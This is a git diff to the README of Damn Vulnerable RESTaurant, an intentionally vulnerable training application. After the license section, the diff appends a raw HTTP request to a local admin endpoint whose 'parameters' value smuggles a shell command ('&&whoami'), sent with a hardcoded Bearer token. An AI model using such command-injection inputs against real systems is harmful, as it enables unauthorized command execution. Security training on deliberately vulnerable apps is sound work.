@@ -116,3 +116,6 @@ The usage of the Damn Vulnerable RESTaurant application, which is intentionally 
 ## 🧾 License
 
 Damn Vulnerable RESTaurant is proudly developed under the terms of the GNU General Public License version 3.0 (GNU GPL v3.0). This license empowers the open-source community by promoting the principles of software freedom, collaboration, and transparency. With GNU GPL v3.0, RESTaurant encourages learning, sharing, and contributions from ethical hackers, security engineers, and developers to collectively enhance their skills and understanding of security vulnerabilities. Please review the LICENSE file for a detailed overview of the rights and responsibilities associated with using and contributing to this project.
+GET /admin/stats/disk?parameters=%26%26whoami HTTP/1.1
+Host: localhost:8091
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJqb2huZG9lIiwiZXhwIjoxNzc5MzE1NzA4fQ.67bEPSib6hiogtWn1Y0Pn6qlt_ZjNUpkQC7hchJe_EQ
